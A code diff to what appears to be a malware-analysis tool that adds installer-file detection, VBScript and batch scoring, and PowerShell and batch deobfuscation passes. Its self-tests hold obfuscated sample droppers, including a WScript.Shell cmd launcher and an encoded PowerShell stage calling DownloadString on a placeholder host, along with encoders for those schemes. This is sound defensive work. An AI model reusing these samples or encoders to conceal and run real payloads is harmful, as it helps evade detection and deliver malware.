@@ -83,7 +83,7 @@ from typing import Any, Callable, Iterable, Iterator, Optional
 
 APP_NAME = "NonPE Analyser"
 APP_SLUG = "NonPE_Analyser"
-VERSION = "1.0.0"
+VERSION = "1.1.0"
 DEFAULT_HOST = "127.0.0.1"
 DEFAULT_PORT = 8765
 SCRIPT_PATH = Path(__file__).resolve()
@@ -2274,6 +2274,27 @@ def _tri_head_text(data: bytes, n: int = 8192) -> str:
 
 # --- binary formats ----------------------------------------------------------
 
+#: root-storage CLSIDs of Windows Installer database / patch / transform files
+_TRI_MSI_CLSIDS = {uuid.UUID("000C1084-0000-0000-C000-000000000046").bytes_le: "msi",
+                   uuid.UUID("000C1086-0000-0000-C000-000000000046").bytes_le: "msp",
+                   uuid.UUID("000C1082-0000-0000-C000-000000000046").bytes_le: "mst"}
+
+
+def _tri_ole_root_clsid(data: bytes) -> bytes | None:
+    """CLSID of the OLE2 root directory entry (None when the header is malformed)."""
+    try:
+        shift = struct.unpack_from("<H", data, 0x1E)[0]
+        if not 7 <= shift <= 16:
+            return None
+        sid = struct.unpack_from("<I", data, 0x30)[0]
+        off = (sid + 1) << shift
+        if sid >= 0xFFFFFFFA or off + 0x60 > len(data):
+            return None
+        return data[off + 0x50: off + 0x60]
+    except struct.error:
+        return None
+
+
 @detector("ole2", priority=10)
 def _tri_detect_ole(data: bytes, filename: str = "") -> dict | None:
     """OLE2 compound file; MSG when ``__substg1.0_`` streams exist."""
@@ -2283,6 +2304,12 @@ def _tri_detect_ole(data: bytes, filename: str = "") -> dict | None:
     if "__substg1.0_".encode("utf-16-le") in head or "__properties_version1.0".encode(
             "utf-16-le") in head:
         return {"kind": "msg", "lang": None, "confidence": 0.97, "detail": "Outlook MSG (OLE2)"}
+    msi = _tri_ole_root_clsid(data)
+    if msi in _TRI_MSI_CLSIDS:
+        ext = _TRI_MSI_CLSIDS[msi]
+        return {"kind": "ole", "lang": None, "confidence": 0.96, "subtype": ext,
+                "detail": f"Windows Installer {'package' if ext == 'msi' else 'patch' if ext == 'msp' else 'transform'}"
+                          f" (.{ext})"}
     sub = "ole"
     for stream, name in (("WordDocument", "doc"), ("Workbook", "xls"), ("Book", "xls"),
                          ("PowerPoint Document", "ppt"), ("EncryptedPackage", "encrypted-ooxml"),
@@ -2706,6 +2733,9 @@ _TRI_LANG_FEATURES: dict[str, list[tuple[re.Pattern, float]]] = {
         (_tri_rx(r"^[ \t]*(?:Wend|Loop|Next)\b"), 1.0),
         (_tri_rx(r"\"\s*&\s*\w|\w\s*&\s*\""), 1.0),
         (_tri_rx(r"^[ \t]*'.*$|^[ \t]*Rem\s"), 0.5),
+        # identifier = "string" statements (also ':'-separated on one line); batch needs `set`
+        (_tri_rx(r"(?:^|:)[ \t]*[A-Za-z_]\w*[ \t]*=[ \t]*\"(?:[^\"\r\n]|\"\")*\"[ \t]*(?::|$)"), 2.0),
+        (_tri_rx(r"\)\s*\.(?:Run|Exec|ShellExecute|RegWrite)\b\s*[(\"]?"), 2.0),
     ],
     "vba": [
         (_tri_rx(r"^[ \t]*Attribute\s+VB_\w+"), 5.0),
@@ -2750,6 +2780,22 @@ _TRI_LANG_FEATURES: dict[str, list[tuple[re.Pattern, float]]] = {
 }
 
 
+_TRI_VBS_STR = re.compile(r'"(?:[^"\r\n]|"")*"')
+_TRI_VBS_SYNTAX = (
+    re.compile(r"(?:^|:)[ \t]*[A-Za-z_]\w*[ \t]*=[ \t]*\"", re.M),          # x = "..."
+    re.compile(r"\"[ \t]*&[ \t]*[A-Za-z_]\w*[ \t]*&[ \t]*\""),               # "a" & x & "b"
+    re.compile(r"\bCreateObject\s*\(", re.I),
+    re.compile(r"\)\s*\.(?:Run|Exec)\b|^[ \t]*Set\s+\w+\s*=", re.I | re.M),
+    re.compile(r"^[ \t]*(?:Dim|Sub|Function|End\s+(?:If|Sub|Function))\b", re.I | re.M),
+)
+
+
+def _tri_vbs_syntax(text: str) -> int:
+    """Number of distinct VBScript syntax traits outside of what batch can express."""
+    t = text[:262144]
+    return sum(1 for rx in _TRI_VBS_SYNTAX if rx.search(t))
+
+
 def _tri_lang_scores(text: str) -> dict[str, float]:
     if len(text) > 262144:
         # code after a huge comment / data block (padding droppers): sample head and tail,
@@ -2768,6 +2814,16 @@ def _tri_lang_scores(text: str) -> dict[str, float]:
             if n:
                 s += w * (1.0 + math.log2(n))
         scores[lang] = s
+    # VBScript that builds a cmd line: batch tokens (set/&&/cmd /c/%var%) living only inside VBS
+    # string literals must not outvote the VBS syntax around them
+    if scores.get("vbscript", 0) > 0 and scores.get("batch", 0) > 0 and _tri_vbs_syntax(t) >= 2:
+        stripped = _TRI_VBS_STR.sub('""', t)
+        sb = 0.0
+        for rx, w in _TRI_LANG_FEATURES["batch"]:
+            n = len(rx.findall(stripped)[:50])
+            if n:
+                sb += w * (1.0 + math.log2(n))
+        scores["batch"] = min(scores["batch"], sb)
     # VBA shares the VBScript feature set
     if scores.get("vba", 0) > 0:
         scores["vba"] += 0.5 * scores.get("vbscript", 0)
@@ -2992,6 +3048,13 @@ _TRI_FP_LEVEL = {
 }
 
 
+_TRI_NET_STATIC = re.compile(r"\[(?:System\.)?[A-Za-z_][\w.]{0,60}(?:\[\])?\]::[A-Za-z_]\w*")
+#: crypto / compression primitives: obfuscation only when they work on embedded data
+_TRI_CRYPTO_FPS = {"inline_aes", "inline_rc4", "xor_loop", "inline_gzip"}
+_TRI_DATA_FPS = {"base64_blob", "hex_blob", "decimal_array", "high_entropy_strings", "ps_encoded_command",
+                 "ps_securestring_key", "vbe_encoded"}
+
+
 def obfuscation_measure(text: str, fps: list[dict], ent: float, lang: str | None) -> dict:
     """Weighted fingerprint-hit count per level.
 
@@ -3005,6 +3068,10 @@ def obfuscation_measure(text: str, fps: list[dict], ent: float, lang: str | None
         levels[f"L{_TRI_FP_LEVEL.get(f['id'], 2)}"] += w
     s = sum(levels.values())
     t = text[:262144]
+    if t and "]::" in t:
+        # plain .NET static calls ([IntPtr]::Zero, [Array]::Copy) are punctuation-heavy but
+        # not obfuscation: count them as one word each
+        t = _TRI_NET_STATIC.sub("Static", t)
     if t:
         letters = sum(ch.isalpha() for ch in t)
         spaces = sum(ch.isspace() for ch in t)
@@ -3071,6 +3138,7 @@ def triage(data: bytes, filename: str = "") -> dict:
     enc: list[str] = []
     score = 0.0
     measure = {"score": 0.0, "raw": 0.0, "levels": {"L1": 0.0, "L2": 0.0, "L3": 0.0}}
+    crypto_runtime = False
     if kind == "script" or (kind in ("binary", "unknown") and pr > 0.7):
         text = decode_text(data[: LIMITS["max_regex_input"]])
         if lang == "powershell":
@@ -3085,9 +3153,16 @@ def triage(data: bytes, filename: str = "") -> dict:
             fps.append({"id": "utf16le_text", "name": "UTF-16LE text", "technique": "UTF-16LE encoding",
                         "count": 1})
         enc = _tri_encodings(data, text, fps)
-        measure = obfuscation_measure(text, fps, entropy(text[: 1 << 20].encode("utf-8", "replace")),
-                                      lang)
+        tent = entropy(text[: 1 << 20].encode("utf-8", "replace"))
+        measure = obfuscation_measure(text, fps, tent, lang)
         score = measure["score"]
+        ids = {f["id"] for f in fps}
+        if ids & _TRI_CRYPTO_FPS and not ids & _TRI_DATA_FPS and score >= 0.35:
+            # AES/XOR/GZip over data fetched at runtime (no embedded ciphertext): the code
+            # itself is readable, so it is not an undecoded obfuscated layer
+            rest = obfuscation_measure(text, [f for f in fps if f["id"] not in _TRI_CRYPTO_FPS], tent, lang)
+            if rest["score"] < 0.35:
+                crypto_runtime = True
     elif kind == "binary" and ent > 7.2:
         enc = ["high_entropy"]
     out = {
@@ -3095,7 +3170,8 @@ def triage(data: bytes, filename: str = "") -> dict:
         "detail": best.get("detail", ""), "subtype": best.get("subtype"),
         "detector": best.get("detector"),
         "encodings": enc, "fingerprints": fps, "entropy": round(ent, 3),
-        "printable_ratio": round(pr, 3), "obfuscated": score >= 0.35,
+        "printable_ratio": round(pr, 3), "obfuscated": score >= 0.35 and not crypto_runtime,
+        "crypto_on_runtime_data": crypto_runtime,
         "obfuscation_score": score, "obfuscation_raw": measure["raw"],
         "obfuscation_levels": measure["levels"], "magic": data[:16].hex(), "size": len(data),
     }
@@ -3131,6 +3207,12 @@ def _st_triage_binary() -> None:
     def k(data: bytes) -> dict:
         return triage(data, "x.txt")       # wrong extension on purpose
     assert k(_TRI_OLE_MAGIC + b"\x00" * 600 + "WordDocument".encode("utf-16-le"))["kind"] == "ole"
+    msi = bytearray(_TRI_OLE_MAGIC + b"\x00" * (1024 - 8))
+    struct.pack_into("<H", msi, 0x1E, 9)
+    struct.pack_into("<I", msi, 0x30, 0)
+    msi[512 + 0x50:512 + 0x60] = uuid.UUID("000C1084-0000-0000-C000-000000000046").bytes_le
+    t = k(bytes(msi))
+    assert t["kind"] == "ole" and t["subtype"] == "msi" and "Windows Installer package" in t["detail"], t
     msg = _TRI_OLE_MAGIC + b"\x00" * 600 + "__substg1.0_0037001F".encode("utf-16-le")
     assert k(msg)["kind"] == "msg"
     docm = _tri_mk_zip({"[Content_Types].xml": _tri_ct(
@@ -3250,6 +3332,20 @@ def _st_tri_ps_long_vars() -> None:
     assert t["lang"] == "powershell", t["lang"]
     assert "base64_blob" not in {f["id"] for f in t["fingerprints"]}, t["fingerprints"]
     assert not t["obfuscated"], t
+
+
+@selftest("triage: VBScript building a cmd line is VBScript, not batch", "pipeline")
+def _st_tri_vbs_vs_batch() -> None:
+    vbs = ('a1 = "cript.Sh": b2 = "ell": CreateObject("WS" & a1 & b2).Run "cmd /V /D /c ""set x=hello'
+           '&&set y=wor&&echo !x! %y%ld&&start cmd /c echo done"" ", 0, False\n')
+    t = triage(vbs.encode())
+    assert t["lang"] == "vbscript", (t["lang"], _tri_lang_scores(vbs))
+    assert triage(b'@echo off\nset a=hello\nset b=x\ncmd /c "echo %a%&&echo %b%"\n')["lang"] == "batch"
+    # AES over data fetched at runtime (no embedded ciphertext) is not undecoded obfuscation
+    ps = ("$a = [Security.Cryptography.Aes]::Create()\n$d = $a.CreateDecryptor().TransformFinalBlock($b, 0, $n)\n"
+          "[IntPtr]::Zero; [Array]::Copy($d, $e, 4); Write-Host \"hello\"\n")
+    t = triage(ps.encode())
+    assert not t["obfuscated"] and t["crypto_on_runtime_data"], t
 
 
 # ----- part: 30_pipeline.py ----------------------------------------------
@@ -8347,8 +8443,66 @@ def _psf_dead_stores(text: str, names: set[str]) -> str:
     return text
 
 
+# --- numeric-array character loops ----------------------------------------------------
+# $a=@(-19414,...);$s='';for($i=0;$i -lt $a.Length;$i++){$s+=[char]([int64]$a[$i]+19497)}
+# folds to $s='...' (any names, + / - / -bxor offset, optional integer cast, Length/Count).
+
+_PS_NUMLOOP_RX = re.compile(
+    r"(?is)\$(?P<arr>\w{1,64})\s*=\s*(?:\[(?:int|int32|int64|long|object)\[\]\]\s*)?@?\(\s*"
+    r"(?P<nums>-?\d{1,12}(?:\s*,\s*-?\d{1,12}){0,8191})\s*\)\s*(?:;|\r?\n)\s*"
+    r"\$(?P<out>\w{1,64})\s*=\s*(?:''|\"\")\s*(?:;|\r?\n)\s*"
+    r"for\s*\(\s*\$(?P<i>\w{1,64})\s*=\s*0\s*;\s*\$(?P=i)\s*-lt\s*\$(?P=arr)\.(?:Length|Count)\s*;\s*"
+    r"\$(?P=i)\s*\+\+\s*\)\s*\{\s*"
+    r"\$(?P=out)\s*(?:\+=|=\s*\$(?P=out)\s*\+)\s*\[char\]\s*\(\s*\(?\s*"
+    r"(?:\[(?:int|int32|int64|long|double|decimal)\]\s*)?\$(?P=arr)\s*\[\s*\$(?P=i)\s*\]\s*\)?\s*"
+    r"(?P<op>[+-]|-bxor)\s*\(?\s*(?P<k>-?\d{1,12})\s*\)?\s*\)\s*;?\s*\}\s*;?")
+
+
+def _ps_numloop_decode(nums: str, op: str, k: int) -> str | None:
+    """Decode the char codes of one numeric-array loop (None when not a valid string)."""
+    out = []
+    for v in _PS_SEP_RX.split(nums.strip()):
+        n = int(v)
+        c = n + k if op == "+" else n - k if op == "-" else n ^ k
+        if not 0 <= c <= 0x10FFFF or 0xD800 <= c <= 0xDFFF:
+            return None
+        out.append(chr(c))
+    return "".join(out)
+
+
+def _ps_p_numloop(st: _PsState) -> int:
+    """Constant-fold numeric-array ``[char]`` accumulation loops into string literals."""
+    text = st.text
+    if "[char]" not in text.lower():
+        return 0
+    toks: _PsToks | None = None
+    pieces: list[str] = []
+    last = n = 0
+    for m in _PS_NUMLOOP_RX.finditer(text[: LIMITS["max_regex_input"]]):
+        if toks is None:
+            toks = _PsToks(text)
+        if toks.kind_at(m.start()) != "code" or not toks.span_ok(m.start(), m.end()):
+            continue
+        dec = _ps_numloop_decode(m.group("nums"), m.group("op").lower(), int(m.group("k")))
+        if dec is None or printable_ratio(dec) < 0.8:
+            continue
+        arr = m.group("arr")
+        rest = text[:m.start()] + text[m.end():]
+        keep_arr = re.search(r"(?i)\$" + re.escape(arr) + r"(?!\w)", rest) is not None
+        rep = (f"${arr}=@({m.group('nums')});" if keep_arr else "") + f"${m.group('out')}={_ps_q(dec)};"
+        pieces.append(text[last:m.start()])
+        pieces.append(rep)
+        last = m.end()
+        n += 1
+    if n:
+        pieces.append(text[last:])
+        st.text = "".join(pieces)
+        st.tech("Numeric-array character loop")
+    return n
+
+
 _PS_PASSES: list[Callable[[_PsState], int]] = [
-    _ps_p_backtick, _ps_p_enc, _ps_p_cmdline, _ps_p_autovars, _ps_p_cmdlookup, _ps_p_varsubst,
+    _ps_p_backtick, _ps_p_enc, _ps_p_cmdline, _ps_p_autovars, _ps_p_cmdlookup, _ps_p_numloop, _ps_p_varsubst,
     _ps_p_fold, _ps_p_char, _ps_p_foreach, _ps_p_index, _ps_p_split, _ps_p_format, _ps_p_concat,
     _ps_p_replace, _ps_p_join, _ps_p_reverse, _ps_p_securestring, _ps_p_gzip, _ps_p_b64,
     _ps_p_parens, _ps_p_alias, _ps_p_invoke, _ps_p_iex, _ps_p_case,
@@ -8989,6 +9143,179 @@ def _st_ps_b64_getstring() -> None:
         ctx.cleanup()
 
 
+# --- word-dictionary (nibble / byte) encoding ---------------------------------------------
+# $D='w0 w1 ... w15'; $P='w3 w9 w0 ...'; byte[i/2] = (IndexOf(D, P[i]) -shl 4) -bor IndexOf(D, P[i+1])
+# (16 words: one word per nibble; 256 words: one word per byte), then Encoding.GetString and
+# ScriptBlock::Create / iex.  Structure based: no identifier or word list is assumed.
+
+_PS_WD_ARR = re.compile(r"@?\(\s*(?:['\"][^'\"\s]{1,40}['\"]\s*,\s*){15,255}['\"][^'\"\s]{1,40}['\"]\s*\)")
+_PS_WD_MAX_PAYLOAD = 32 * 1024 * 1024
+_PS_WD_EXEC = re.compile(r"(?i)scriptblock|invoke-expression|\biex\b|CreateDelegate|\.Invoke\(|&\s*\$")
+
+
+def _ps_wd_literals(text: str) -> list[str]:
+    """Constant values of every string literal token in ``text`` (quote-aware scan)."""
+    out = []
+    for kind, a, b in _ps_scan(text):
+        if kind in ("sq", "dq", "hsq", "hdq") and b - a >= 5:
+            v = _ps_strval(text[a:b])
+            if v is not None:
+                out.append(v)
+    return out
+
+
+def _ps_wd_dicts(text: str, lits: list[str]) -> list[list[str]]:
+    """Candidate word dictionaries: literals / arrays of exactly 16 or 256 distinct words."""
+    out: list[list[str]] = []
+    for body in lits:
+        if len(body) > 256 * 42:
+            continue
+        words = body.split()
+        if len(words) in (16, 256) and len(set(words)) == len(words) and words not in out:
+            out.append(words)
+    for m in _PS_WD_ARR.finditer(text):
+        words = re.findall(r"['\"]([^'\"\s]{1,40})['\"]", m.group(0))
+        if len(words) in (16, 256) and len(set(words)) == len(words) and words not in out:
+            out.append(words)
+    return out[:16]
+
+
+def _ps_wd_text(data: bytes) -> str | None:
+    """Bytes as script text (UTF-8 / UTF-16) when they look like text, else None."""
+    if data[:2] in (b"\xff\xfe", b"\xfe\xff") or (len(data) > 8 and data[1:64:2].count(0) > 24):
+        enc = "utf-16-be" if data[:2] == b"\xfe\xff" else "utf-16-le"
+        txt = data.decode(enc, "replace").lstrip("\ufeff")
+    else:
+        txt = data.decode("utf-8", "replace").lstrip("\ufeff")
+    return txt if txt.strip() and printable_ratio(txt[:8192]) >= 0.85 else None
+
+
+def ps_word_dict_decode(text: str) -> list[tuple[bytes, int]]:
+    """Decode word-dictionary encoded literals in ``text``: list of (bytes, dictionary size).
+
+    Fires only when at least 95 % of a large literal's tokens belong to one
+    16- or 256-word dictionary literal in the same script.
+    """
+    body = text[: LIMITS["max_regex_input"]]
+    if len(body) < 256:
+        return []
+    lits = _ps_wd_literals(body)
+    dicts = _ps_wd_dicts(body, lits)
+    if not dicts:
+        return []
+    results: list[tuple[bytes, int]] = []
+    for lit in lits:
+        if len(lit) < 200 or len(lit) > _PS_WD_MAX_PAYLOAD:
+            continue
+        toks = lit.split()
+        if len(toks) < 32:
+            continue
+        for words in dicts:
+            if toks == words:
+                continue
+            index = {w: i for i, w in enumerate(words)}
+            hits = sum(1 for t in toks if t in index)
+            if hits < 0.95 * len(toks):
+                continue
+            idx = [index[t] for t in toks if t in index]
+            if len(words) == 256:
+                cands = [bytes(idx)]
+            else:
+                pairs = len(idx) // 2
+                hi = bytes((idx[2 * j] << 4) | idx[2 * j + 1] for j in range(pairs))
+                lo = bytes((idx[2 * j + 1] << 4) | idx[2 * j] for j in range(pairs))
+                cands = [hi, lo]
+            best = next((c for c in cands if _ps_wd_text(c) is not None or c[:2] == b"MZ"), cands[0])
+            results.append((best, len(words)))
+            break
+        if len(results) >= 4:
+            break
+    return results
+
+
+@engine("ps-word-dict", "python", ["powershell"], priority=24)
+def _eng_ps_word_dict(ctx: AnalysisContext, layer: Layer) -> list[Child] | None:
+    """Word-dictionary nibble/byte encoded stages: decode the word literal offline."""
+    text = layer.text
+    if len(text) < 256 or len(text) > LIMITS["max_regex_input"] or "indexof" not in text.lower():
+        return None
+    kids: list[Child] = []
+    runs = bool(_PS_WD_EXEC.search(text))
+    for data, size in ps_word_dict_decode(text):
+        tech = "Word-dictionary %s encoding (%d words)" % ("nibble" if size == 16 else "byte", size)
+        txt = _ps_wd_text(data)
+        if txt is not None:
+            note = "decoded stage is executed via ScriptBlock/Invoke" if runs else ""
+            kids.append(Child(txt.encode("utf-8"), tech, "ps-word-dict", kind="script",
+                              lang="powershell" if runs or re.search(r"\$\w+\s*=", txt) else None,
+                              source=layer.label(), note=note,
+                              meta={"techniques": [tech], "dynamic_exec": runs}))
+        else:
+            kids.append(Child(data, tech, "ps-word-dict", is_payload=True, name="word_dict_payload.bin",
+                              kind="pe" if data[:2] == b"MZ" else None, source=layer.label()))
+    return kids or None
+
+
+def _ps_wd_encode(code: str, words: list[str]) -> str:
+    """Encode ``code`` (UTF-8) as a space separated nibble word list (selftest helper)."""
+    out = []
+    for b in code.encode("utf-8"):
+        out += [words[b >> 4], words[b & 15]]
+    return " ".join(out)
+
+
+def _ps_numloop_encode(var: str, s: str, k: int) -> str:
+    """``$var`` built by a numeric-array char loop with offset ``k`` (selftest helper)."""
+    nums = ",".join(str(ord(c) - k) for c in s)
+    return (f"$a{var}=@({nums});${var}='';for($q=0;$q -lt $a{var}.Length;$q++)"
+            f"{{${var}+=[char]([int64]$a{var}[$q]+{k});}};")
+
+
+@selftest("ps numeric-array char loops fold and inline (+/-/bxor, any names)", "scripts")
+def _st_ps_numloop() -> None:
+    code = _ps_numloop_encode("cmd", "Write-Host", 19497) + "\n& $cmd 'hello'\n"
+    st = ps_simplify_run(code)
+    assert "Write-Host 'hello'" in st.text or "Write-Host \"hello\"" in st.text, st.text
+    assert "Numeric-array character loop" in st.techniques, st.techniques
+    neg = "$b=@(120,105);$t = \"\";for ($j = 0; $j -lt $b.Count; $j++) { $t += [char]($b[$j] - 1) }\nWrite-Host $t"
+    assert "Write-Host 'wh'" in ps_simplify_run(neg).text
+    xr = "$c=@(%s);$u='';for($n=0;$n -lt $c.Length;$n++){$u+=[char]([int]$c[$n] -bxor 7)};$u" % ",".join(
+        str(ord(ch) ^ 7) for ch in "https://example.test/x")
+    assert "'https://example.test/x'" in ps_simplify_run(xr).text
+    # an array that does not decode to text is left alone
+    bad = "$c=@(1,2,3);$u='';for($n=0;$n -lt $c.Length;$n++){$u+=[char]($c[$n]+0)};$u"
+    assert "Numeric-array character loop" not in ps_simplify_run(bad).techniques
+
+
+@selftest("ps word-dictionary nibble encoding decodes to a child PowerShell stage", "scripts")
+def _st_ps_word_dict() -> None:
+    words = ("amber basil cedar delta ember fable gamut harbor iris jasper koala lumen "
+             "maple nectar onyx pearl").split()
+    inner = _ps_numloop_encode("w", "Write-Host", 977) + "\n& $w \"hello\"\n(New-Object Net.WebClient).DownloadString('https://login.example.test/a')\n"
+    ps = ("$d='%s'\n$p='%s'\n$dw=$d.Split(' ',[System.StringSplitOptions]::RemoveEmptyEntries)\n"
+          "$pw=$p.Split(' ',[System.StringSplitOptions]::RemoveEmptyEntries)\n$e2=2;$e4=4\n"
+          "$b=New-Object Byte[] ($pw.Length/$e2)\nfor($i=0;$i -lt $pw.Length;$i+=$e2){$h=[Array]::IndexOf($dw,$pw[$i])\n"
+          "$l=[Array]::IndexOf($dw,$pw[$i+1]);$b[$i/$e2]=($h -shl $e4) -bor $l}\n"
+          "$t=[System.Text.Encoding]::UTF8.GetString($b)\n& ([scriptblock]::Create($t))\n") % (
+        " ".join(words), _ps_wd_encode(inner, words))
+    got = ps_word_dict_decode(ps)
+    assert got and got[0] == (inner.encode(), 16), got
+    ctx = AnalysisContext(ps.encode(), "w.ps1")
+    try:
+        lyr = ctx.add_layer(ps.encode())
+        lyr.kind, lyr.lang = "script", "powershell"
+        kids = _eng_ps_word_dict(ctx, lyr)
+        assert kids and kids[0].lang == "powershell" and kids[0].data == inner.encode(), kids
+        st = ps_simplify_run(kids[0].data.decode())
+        assert "Write-Host \"hello\"" in st.text and "login.example.test" in st.text, st.text
+    finally:
+        ctx.cleanup()
+    # < 95 % dictionary coverage: nothing
+    noisy = ps.replace(_ps_wd_encode(inner, words), _ps_wd_encode(inner, words) + " zz" * 400)
+    assert ps_word_dict_decode(noisy) == []
+    assert ps_word_dict_decode("$x='a b c d e f g h i j k l m n o p'\n" + "Write-Host hi\n" * 40) == []
+
+
 # ----- part: 41_deob_bat.py ----------------------------------------------
 # =============================================================================
 # DEOBFUSCATORS  (batch / cmd expansion engine)
@@ -9123,6 +9450,7 @@ class _BatState:
         self.notes: list[str] = []
         self.ps_extra: list[str] = []    # PowerShell fed through stdin (echo ... | powershell -)
         self.out_chars = 0
+        self.files: list[tuple[str, str]] = []   # (path, text) written by echo/set /p > script file
 
     def tech(self, name: str) -> None:
         if name not in self.techniques:
@@ -9324,6 +9652,9 @@ def _bat_carets(text: str, st: _BatState) -> str:
     return "".join(out)
 
 
+_BAT_BLOCK_OPEN = re.compile(r"(?is)^\s*@?\s*$|^\s*@?\s*(?:if|for)\b|.*\b(?:do|else)\s*$")
+
+
 def _bat_split_commands(line: str) -> list[str]:
     """Split on ``&``, ``&&``, ``||`` outside quotes, parentheses and caret escapes."""
     parts: list[str] = []
@@ -9339,8 +9670,8 @@ def _bat_split_commands(line: str) -> list[str]:
             continue
         if c == '"':
             q = not q
-        elif not q and c == "(":
-            depth += 1
+        elif not q and c == "(" and (depth or _BAT_BLOCK_OPEN.match("".join(cur))):
+            depth += 1                # a block only where a command / IF / FOR body starts
         elif not q and c == ")" and depth:
             depth -= 1
         elif not q and depth == 0 and c in "&|":
@@ -9686,12 +10017,38 @@ def _bat_if(cmd: str, st: _BatState) -> bool | str:
     return jump[0] if jump else True
 
 
+_BAT_PCT_REF = re.compile(r"%([^%\s:=]{1,64})(:[^%\r\n]{1,200})?%")
+
+
+def _bat_same_line_vars(cmd: str, st: _BatState) -> str:
+    """``cmd /c "set a=..&&echo %a:x=%"``: cmd expands the whole line before the SET
+    runs, but droppers chain several ``cmd`` levels so the reference resolves in the
+    next one.  For analysis, resolve references to variables set earlier on the same
+    line once they are defined (outer-level ``%`` already ran and left them literal)."""
+    if "%" not in cmd or not st.cmdline_mode:
+        return cmd
+
+    def rep(m: re.Match) -> str:
+        val = st.env.get(m.group(1))
+        if val is None or m.group(1).lower() in {k.lower() for k in _BAT_DEFAULT_ENV}:
+            return m.group(0)
+        st.tech("Same-line variable resolution (chained cmd)")
+        if m.group(2):
+            r = _bat_modify(val, m.group(2)[1:], st)
+            return r if r is not None else m.group(0)
+        return val
+    return _BAT_PCT_REF.sub(rep, cmd)
+
+
 def _bat_exec(cmd: str, st: _BatState, from_block: bool = False) -> str | None:
     """Execute (model) one command; returns a goto/call target or None."""
     st.steps += 1
     if st.steps > _BAT_MAX_STEPS:
         return None
-    cmd = _bat_carets(cmd, st).lstrip().rstrip("\r\n")      # phase 2
+    if st.cmdline_mode and st.depth == 0 and _BAT_CMDLINE_RX.match(cmd):
+        cmd = cmd.lstrip().rstrip("\r\n")    # process command line: the child cmd parses the carets
+    else:
+        cmd = _bat_carets(cmd, st).lstrip().rstrip("\r\n")      # phase 2
     head = cmd.lstrip("@").lstrip()[:4].lower()
     if head.startswith("("):
         pass                     # block: phase 5 runs per command inside it
@@ -9721,6 +10078,11 @@ def _bat_exec(cmd: str, st: _BatState, from_block: bool = False) -> str | None:
     m = re.match(r'(?is)^set\s*/p\s+"?([^=]+)=', core)
     if m:
         st.env.set(m.group(1), "")
+        if re.search(r"(?i)<\s*nul\b|>", core):
+            # `set /p x="text" <nul > file` writes the prompt text (echo without newline)
+            st.tech("SET /P prompt written to a file")
+            st.emit(("@" if echo_off else "") + core.rstrip())
+            _bat_note_file(core, st)
         return None
     m = re.match(r'(?is)^set\s+"([^=]+)=(.*)"[^"]*$', core) or re.match(r'(?is)^set\s+([^"=\s][^=]*)=(.*)$', core)
     if m:
@@ -9765,7 +10127,7 @@ def _bat_exec(cmd: str, st: _BatState, from_block: bool = False) -> str | None:
         if r:
             return None
     m = re.match(r'(?is)^(?:start\s+(?:/\w+\s+)*(?:"[^"]*"\s+)?)?(?:"?(?:%\w+%|[\w:\\. ()-]*\\)?cmd(?:\.exe)?"?)'
-                 r'\s+(?P<flags>(?:/[a-z](?::\w+)?\s+)*)/[ck]\s*(?P<rest>.+)$', core)
+                 r'\s*(?P<flags>(?:/[a-z](?::\w+)?\s*)*?)/[ck]\s*(?P<rest>.+)$', core)
     if m and st.depth < 6:
         rest = _bat_unph(m.group("rest")).strip()
         if rest.startswith('"') and rest.endswith('"') and len(rest) > 1:
@@ -9773,12 +10135,15 @@ def _bat_exec(cmd: str, st: _BatState, from_block: bool = False) -> str | None:
         st.tech("Nested cmd /c command")
         sub = _BatState(cmdline_mode=True)
         sub.env, sub.depth = st.env, st.depth + 1
-        sub.delayed = "/v:on" in m.group("flags").lower() or st.delayed
+        flags = m.group("flags").lower().replace(" ", "")
+        sub.delayed = bool(re.search(r"/v(?::on)?(?:/|$)", flags)) or st.delayed
         sub.steps = st.steps
         sub.branches, sub.notes, sub.ps_extra = st.branches, st.notes, st.ps_extra
+        sub.files = st.files
         before = len(st.out)
         expanded = _bat_expand_percent(rest, sub)
         for c in _bat_split_commands(expanded):
+            c = _bat_same_line_vars(c, sub)
             _bat_exec(c, sub, from_block=True)
         st.out.extend(sub.out)
         for t in sub.techniques:
@@ -9793,8 +10158,33 @@ def _bat_exec(cmd: str, st: _BatState, from_block: bool = False) -> str | None:
         return "exit"
     if re.search(r"(?i)(?:powershell|pwsh)", core):
         core = _bat_ps_handoff(_bat_unph(core), st)
+    if re.match(r"(?i)echo[ .]", core):
+        _bat_note_file(core, st)
     st.emit(("@" if echo_off else "") + core)
     return None
+
+
+_BAT_WRITE_RX = re.compile(r'(?is)^(?:echo[ .]|set\s*/p\s+"?[^=]+=)(?P<t>.*?)\s*(?:<\s*nul\s*)?(?:1)?(?P<app>>>?)\s*'
+                           r'"?(?P<p>[^"|&<>\r\n]+?\.(?:vbs|vbe|js|jse|wsf|hta|ps1|bat|cmd|sct))"?(?=\s|\||$)')
+
+
+def _bat_note_file(core: str, st: _BatState) -> None:
+    """Remember script text written with ``echo ... > x.vbs`` / ``set /p x="..." <nul > x.vbs``."""
+    m = _BAT_WRITE_RX.match(_bat_unph(core).strip())
+    if not m or len(st.files) >= 32:
+        return
+    text = m.group("t").strip()
+    if core.lower().startswith("set") and len(text) >= 2 and text[0] == '"' and text[-1] == '"':
+        text = text[1:-1]
+    text = text.replace("\r", "")
+    if not text.strip():
+        return
+    path = m.group("p").strip()
+    for i, (p, old) in enumerate(st.files):
+        if p.lower() == path.lower():
+            st.files[i] = (p, (old + "\n" + text) if m.group("app") == ">>" else text)
+            return
+    st.files.append((path, text))
 
 
 _BAT_STDIN_RX = re.compile(
@@ -9860,6 +10250,16 @@ def _bat_logical_lines(text: str) -> list[str]:
     return out
 
 
+_BAT_CMDLINE_RX = re.compile(r'(?is)^\s*"?(?:[\w:\\. ()-]*\\)?cmd(?:\.exe)?"?\s*(?:/[a-z](?::\w+)?\s*)*?/[ck]\b')
+
+
+def bat_is_cmdline(text: str) -> bool:
+    """A single ``cmd /c ...`` process command line (e.g. captured from WScript.Shell.Run),
+    which cmd parses as one command line, not as a batch file."""
+    t = text.strip()
+    return "\n" not in t and bool(_BAT_CMDLINE_RX.match(t))
+
+
 def _bat_run(text: str, cmdline_mode: bool = False, script_size: int | None = None) -> _BatState:
     st = _BatState(cmdline_mode=cmdline_mode)
     # %~z0 is the script's own size (anti-analysis: "if %~z0 lss N exit /b")
@@ -9883,7 +10283,8 @@ def _bat_run(text: str, cmdline_mode: bool = False, script_size: int | None = No
         if re.match(r"(?is)\s*@?\s*if\b", line) and _BAT_SANDBOX_VARS.search(line):
             st.env_branch = True
         target = None
-        for cmd in _bat_split_commands(expanded):
